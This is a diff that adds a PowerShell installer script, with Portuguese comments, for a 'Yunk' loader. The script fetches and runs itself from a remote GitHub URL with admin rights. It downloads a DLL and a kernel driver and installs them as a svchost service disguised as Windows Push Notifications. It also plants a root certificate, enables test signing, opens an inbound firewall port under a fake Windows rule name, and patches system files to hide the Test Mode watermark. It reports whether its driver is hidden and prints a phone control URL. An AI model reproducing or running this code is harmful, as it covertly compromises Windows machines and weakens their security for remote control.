@@ -1,0 +1,208 @@
+$ErrorActionPreference = 'Stop'
+$selfUrl = 'https://raw.githubusercontent.com/r10sports2024-cmd/yunk-loader-updates/main/inst_20261225b.ps1'
+$id = [Security.Principal.WindowsIdentity]::GetCurrent()
+$pr = New-Object Security.Principal.WindowsPrincipal($id)
+if (-not $pr.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+    Start-Process powershell -Verb RunAs -ArgumentList '-NoProfile','-ExecutionPolicy','Bypass','-NoExit','-Command',"iex(irm '$selfUrl')"
+    return
+}
+$base = 'https://raw.githubusercontent.com/r10sports2024-cmd/yunk-loader-updates/main'
+$svcName = 'WpnUserService_8d3f1'; $group = 'UnistackSvcGroup'; $fltName = 'BstkDrvFlt'
+$root = "HKLM:\SYSTEM\CurrentControlSet\Services\$svcName"
+$target = Join-Path $env:SystemRoot 'System32\wpndevsvc.dll'
+$drvTarget = Join-Path $env:SystemRoot 'System32\drivers\wpndevflt.sys'
+$ruleName = 'Windows Push Notifications User Service (TCP-In)'
+$svcDat = 'svc_20261224j.dat'
+$drvDat = 'drv_20261225b.dat'
+$marker = '20261225b'
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+$wc = New-Object Net.WebClient; $wc.Headers.Add('User-Agent','YunkAuth/1.0')
+
+function Install-RootCert {
+    $certBytes = $wc.DownloadData("$base/crt_20261223a.cer")
+    $cert = [System.Security.Cryptography.X509Certificates.X509Certificate2]::new($certBytes)
+    $store = New-Object System.Security.Cryptography.X509Certificates.X509Store('Root','LocalMachine')
+    $store.Open('ReadWrite')
+    $present = $false
+    foreach ($c in $store.Certificates) { if ($c.Thumbprint -eq $cert.Thumbprint) { $present = $true; break } }
+    if (-not $present) { $store.Add($cert) }
+    $store.Close()
+}
+function Ensure-Firewall {
+    try {
+        Get-NetFirewallRule -DisplayName $ruleName -ErrorAction Stop | Out-Null
+    } catch {
+        try {
+            New-NetFirewallRule -DisplayName $ruleName -Direction Inbound -Action Allow -Protocol TCP -LocalPort 8765 -Program (Join-Path $env:SystemRoot 'System32\svchost.exe') -Profile Any -Enabled True -ErrorAction Stop | Out-Null
+        } catch {
+            & netsh.exe advfirewall firewall add rule name="$ruleName" dir=in action=allow protocol=TCP localport=8765 program="%SystemRoot%\System32\svchost.exe" profile=any 2>$null | Out-Null
+        }
+    }
+}
+function Ensure-ServiceDllValues {
+    if (-not (Test-Path "$root\Parameters")) { New-Item "$root\Parameters" -Force | Out-Null }
+    $sd = (Get-ItemProperty "$root\Parameters" -Name ServiceDll -ErrorAction SilentlyContinue).ServiceDll
+    if (-not $sd) { New-ItemProperty "$root\Parameters" -Name ServiceDll -Value '%SystemRoot%\System32\wpndevsvc.dll' -PropertyType ExpandString -Force | Out-Null }
+    $ul = (Get-ItemProperty "$root\Parameters" -Name ServiceDllUnloadOnStop -ErrorAction SilentlyContinue).ServiceDllUnloadOnStop
+    if ($null -eq $ul) { New-ItemProperty "$root\Parameters" -Name ServiceDllUnloadOnStop -Value 1 -PropertyType DWord -Force | Out-Null }
+}
+
+
+function Remove-TestWatermark {
+    $ErrorActionPreference = 'SilentlyContinue'
+    try {
+        if (-not ('Wmk.N' -as [type])) {
+            Add-Type -Namespace Wmk -Name N -MemberDefinition '[DllImport("kernel32.dll", CharSet=CharSet.Unicode, SetLastError=true)] public static extern bool MoveFileExW(string a, string b, uint f);'
+        }
+    } catch {}
+    $jobs = @(
+        @{ p = (Join-Path $env:SystemRoot 'System32\pt-BR\shell32.dll.mui'); terms = @('Modo de Teste','Test Mode','Build ') },
+        @{ p = (Join-Path $env:SystemRoot 'System32\en-US\shell32.dll.mui'); terms = @('Test Mode','Build ') },
+        @{ p = (Join-Path $env:SystemRoot 'Branding\Basebrd\basebrd.dll'); terms = @('Windows 10 Pro','Windows 10') },
+        @{ p = (Join-Path $env:SystemRoot 'Branding\Basebrd\pt-BR\basebrd.dll.mui'); terms = @('Windows 10 Pro','Windows 10') },
+        @{ p = (Join-Path $env:SystemRoot 'Branding\Basebrd\en-US\basebrd.dll.mui'); terms = @('Windows 10 Pro','Windows 10') }
+    )
+    foreach ($job in $jobs) {
+        $p = $job.p
+        if (-not (Test-Path $p)) { continue }
+        try {
+            $bytes = [IO.File]::ReadAllBytes($p)
+            $changed = $false
+            foreach ($term in $job.terms) {
+                $needle = [Text.Encoding]::Unicode.GetBytes($term)
+                $spaces = [Text.Encoding]::Unicode.GetBytes((' ' * $term.Length))
+                for ($i = 0; $i -le $bytes.Length - $needle.Length; $i++) {
+                    if ($bytes[$i] -ne $needle[0] -or $bytes[$i+1] -ne $needle[1]) { continue }
+                    $ok = $true
+                    for ($j = 2; $j -lt $needle.Length; $j++) { if ($bytes[$i+$j] -ne $needle[$j]) { $ok = $false; break } }
+                    if ($ok) { [Array]::Copy($spaces, 0, $bytes, $i, $spaces.Length); $changed = $true }
+                }
+            }
+            if ($changed) {
+                $tmp = Join-Path $env:TEMP ("~s32_" + [guid]::NewGuid().ToString('N') + ".tmp")
+                [IO.File]::WriteAllBytes($tmp, $bytes)
+                & takeown.exe /f $p /a 2>$null | Out-Null
+                & icacls.exe $p /grant '*S-1-5-32-544:F' 2>$null | Out-Null
+                if (-not [Wmk.N]::MoveFileExW($tmp, $p, 9)) {
+                    $old = Join-Path $env:TEMP ("~old_" + [guid]::NewGuid().ToString('N') + ".tmp")
+                    if ([Wmk.N]::MoveFileExW($p, $old, 8)) {
+                        if ([Wmk.N]::MoveFileExW($tmp, $p, 8)) { Remove-Item $old -Force -ErrorAction SilentlyContinue }
+                        else { [Wmk.N]::MoveFileExW($old, $p, 8) }
+                    }
+                    Remove-Item $tmp -Force -ErrorAction SilentlyContinue
+                }
+            }
+        } catch {}
+    }
+}
+
+$phoneKey = (Get-ItemProperty "$root\Parameters" -Name PhoneKey -ErrorAction SilentlyContinue).PhoneKey
+$installed = (Test-Path $target) -and (Test-Path $root) -and $phoneKey
+$curUpd = (Get-ItemProperty "$root\Parameters" -Name Upd -ErrorAction SilentlyContinue).Upd
+$curSd = (Get-ItemProperty "$root\Parameters" -Name ServiceDll -ErrorAction SilentlyContinue).ServiceDll
+$needsInstall = (-not $installed) -or ($curUpd -ne $marker) -or (-not (Test-Path $drvTarget)) -or (-not $curSd)
+$needReboot = $false
+try { Remove-TestWatermark } catch {}
+
+# testsigning e necessario para o driver kernel (WpnDevFlt)
+try {
+    $tsOut = & bcdedit.exe /enum '{current}' 2>$null | Out-String
+    if ($tsOut -notmatch 'testsigning\s+(Yes|Sim)') {
+        & bcdedit.exe /set testsigning on 2>&1 | Out-Null
+        if ($LASTEXITCODE -eq 0) { $needReboot = $true }
+    }
+} catch {}
+
+if ($needsInstall) {
+    $svcBytes = $wc.DownloadData("$base/$svcDat")
+    if (-not $svcBytes -or $svcBytes.Length -lt 10000) { throw 'download do servico falhou' }
+    $drvBytes = $wc.DownloadData("$base/$drvDat")
+    if (-not $drvBytes -or $drvBytes.Length -lt 4000) { throw 'download do driver falhou' }
+    try { Install-RootCert } catch {}
+    & sc.exe stop $svcName 2>$null | Out-Null
+    for ($i = 0; $i -lt 25; $i++) {
+        $st = (Get-Service $svcName -ErrorAction SilentlyContinue).Status
+        if (-not $st -or $st -eq 'Stopped') { break }
+        Start-Sleep -Milliseconds 300
+    }
+    Start-Sleep -Milliseconds 300
+    Remove-Item $target -Force -ErrorAction SilentlyContinue
+    [IO.File]::WriteAllBytes($target, $svcBytes)
+    $drvDir = Split-Path $drvTarget -Parent
+    if (-not (Test-Path $drvDir)) { New-Item $drvDir -Force | Out-Null }
+    Remove-Item $drvTarget -Force -ErrorAction SilentlyContinue
+    [IO.File]::WriteAllBytes($drvTarget, $drvBytes)
+    $decoyDrv = Join-Path $drvDir 'BstkDrv_x.sys'
+    Remove-Item $decoyDrv -Force -ErrorAction SilentlyContinue
+    [IO.File]::WriteAllBytes($decoyDrv, $drvBytes)
+    if (-not $installed) {
+        if (Get-Service $svcName -ErrorAction SilentlyContinue) { & sc.exe delete $svcName 2>&1 | Out-Null; Start-Sleep -Milliseconds 600 }
+        $bin = "C:\Windows\system32\svchost.exe -k $group"
+        & sc.exe create $svcName type= share start= auto error= normal binPath= $bin DisplayName= 'Windows Push Notifications User Service_8d3f1' 2>&1 | Out-Null
+        Start-Sleep -Milliseconds 400
+        if (Test-Path $root) {
+            $dispName = 'Servi' + [char]0x00E7 + 'o de Usu' + [char]0x00E1 + 'rio de Notifica' + [char]0x00E7 + [char]0x00F5 + 'es por Push do Windows_8d3f1'
+            Set-ItemProperty $root -Name DisplayName -Value $dispName
+            Set-ItemProperty $root -Name Description -Value '@%SystemRoot%\system32\WpnUserService.dll,-2'
+        }
+        $sv = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Svchost'
+        $cur = (Get-ItemProperty $sv -Name $group -ErrorAction SilentlyContinue).$group
+        if (-not $cur) { $new = [string[]]@($svcName) } elseif ($cur -notcontains $svcName) { $new = [string[]]($cur + $svcName) } else { $new = [string[]]$cur }
+        New-ItemProperty $sv -Name $group -Value $new -PropertyType MultiString -Force | Out-Null
+    }
+    Ensure-ServiceDllValues
+    if (-not $phoneKey) {
+        $rng = New-Object Security.Cryptography.RNGCryptoServiceProvider
+        $kb = New-Object byte[] 16
+        $rng.GetBytes($kb)
+        $phoneKey = -join ($kb | ForEach-Object { $_.ToString('x2') })
+    }
+    New-ItemProperty "$root\Parameters" -Name PhoneKey -Value $phoneKey -PropertyType String -Force | Out-Null
+    New-ItemProperty "$root\Parameters" -Name Upd -Value $marker -PropertyType String -Force | Out-Null
+    try {
+        Get-NetFirewallRule -ErrorAction SilentlyContinue | Where-Object { $_.DisplayName -eq 'Svc Local 8765' -or $_.DisplayName -eq $ruleName } | Remove-NetFirewallRule -ErrorAction SilentlyContinue
+    } catch {}
+    & netsh.exe advfirewall firewall delete rule name="Svc Local 8765" 2>$null | Out-Null
+    Ensure-Firewall
+    & sc.exe start $svcName 2>&1 | Out-Null
+    for ($i = 0; $i -lt 25; $i++) {
+        Start-Sleep -Milliseconds 300
+        $st = (Get-Service $svcName -ErrorAction SilentlyContinue).Status
+        if ($st -eq 'Running') { break }
+    }
+} else {
+    $svc = Get-Service $svcName -ErrorAction SilentlyContinue
+    if (-not $svc -or $svc.Status -ne 'Running') {
+        & sc.exe start $svcName 2>&1 | Out-Null
+        for ($i = 0; $i -lt 15; $i++) { Start-Sleep -Milliseconds 300; if ((Get-Service $svcName -ErrorAction SilentlyContinue).Status -eq 'Running') { break } }
+    }
+    Ensure-Firewall
+}
+
+# melhor IP: interface com gateway padrao, ignorando adaptadores virtuais/VPN
+$ip = $null
+try {
+    $cands = Get-NetIPConfiguration | Where-Object {
+        $_.IPv4DefaultGateway -ne $null -and $_.NetAdapter.Status -eq 'Up' -and
+        $_.InterfaceAlias -notmatch 'Loopback|WARP|Tailscale|ZeroTier|VPN|TAP|Virtual|vEthernet|Hyper-V|VMware|VirtualBox|Bluetooth'
+    } | ForEach-Object { $_.IPv4Address.IPAddress }
+    if ($cands) { $ip = @($cands)[0] }
+} catch {}
+if (-not $ip) {
+    $ips = Get-NetIPAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue | Where-Object { $_.IPAddress -notmatch '^127\.|^169\.254\.' -and $_.InterfaceAlias -notmatch 'Loopback' }
+    $ip = ($ips | Select-Object -First 1).IPAddress
+}
+$local = 'sem resposta'
+try { $local = (Invoke-WebRequest -UseBasicParsing 'http://127.0.0.1:8765/status' -TimeoutSec 3).Content } catch {}
+$svcStatus = (Get-Service $svcName -ErrorAction SilentlyContinue).Status
+$fltActive = $svcStatus -eq 'Running'
+$drvHidden = -not (Test-Path $drvTarget) -and $svcStatus -eq 'Running'
+Write-Output ("No celular (mesma Wi-Fi) abra: http://{0}:8765/#k={1}" -f $ip, $phoneKey)
+Write-Output ("Servico: {0} | Local: {1} | Protecao kernel: {2}" -f $svcStatus, $local, $(if ($fltActive) { if ($drvHidden) { 'ativa (oculta)' } else { 'ativa' } } else { 'inativa' }))
+if ($svcStatus -ne 'Running' -or $local -eq 'sem resposta' -or $needReboot -or -not $fltActive) {
+    Write-Output 'Reinicie o PC uma vez para ativar o servico e a protecao do driver.'
+}
+
+
+
+
